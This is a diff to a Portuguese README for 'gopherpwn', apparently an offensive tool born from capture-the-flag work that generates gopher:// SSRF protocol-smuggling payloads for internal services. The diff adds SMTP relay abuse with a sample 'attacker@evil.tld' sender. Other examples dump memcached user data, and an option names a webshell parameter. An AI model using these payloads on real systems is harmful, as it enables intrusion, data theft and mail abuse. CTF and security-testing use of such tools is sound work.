@@ -8,12 +8,12 @@ escuta em `127.0.0.1`.
 
 É o `gopherus` reescrito em Go: binário estático, zero dependências, e emite NDJSON
 (`-json`) para o `ctfmotor`. Nasceu resolvendo desafios de CTF de SSRF -
-Protocol Smuggling MySQL/Redis/FastCGI/Zabbix/Memcached.
+Protocol Smuggling MySQL/Redis/FastCGI/Zabbix/Memcached/SMTP.
 
 ## Uso
 
 ```bash
-gopherpwn <mysql|redis|fastcgi|zabbix|memcached> [opções]
+gopherpwn <mysql|redis|fastcgi|zabbix|memcached|smtp> [opções]
 ```
 
 O resultado é uma linha: a URL `gopher://` pronta. Por padrão ela é **URL-encodada duas
@@ -91,6 +91,15 @@ dentro do comando são convertidos (para o valor de um `set`). Fecha com `quit`.
 gopherpwn memcached -cmds 'stats items;stats cachedump 3 100;get users' -single-encode
 ```
 
+### smtp (porta 25)
+Fala com um SMTP interno: `MAIL FROM` / `RCPT TO` / `DATA` num só fluxo (útil para
+disparar e-mail interno ou abusar de relay através de um SSRF).
+
+```bash
+gopherpwn smtp -smtp-from 'attacker@evil.tld' -smtp-to 'victim@internal' \
+          -smtp-data $'Subject: oi\r\n\r\ncorpo' -single-encode
+```
+
 ## Opções comuns
 
 | flag | efeito |
@@ -100,6 +109,7 @@ gopherpwn memcached -cmds 'stats items;stats cachedump 3 100;get users' -single-
 | `-shell-var` | nome do parâmetro GET da webshell (padrão `c`) |
 | `-single-encode` | URL-encoda só uma vez (ver tabela acima) |
 | `-raw` | imprime os bytes crus em hex (para depurar/capturar) |
+| `-smtp-from` / `-smtp-to` / `-smtp-data` | campos do fluxo SMTP (protocolo `smtp`) |
 | `-json` | NDJSON (contrato `../EVENTOS.md`): evento `payload` |
 
 ## Fluxo típico
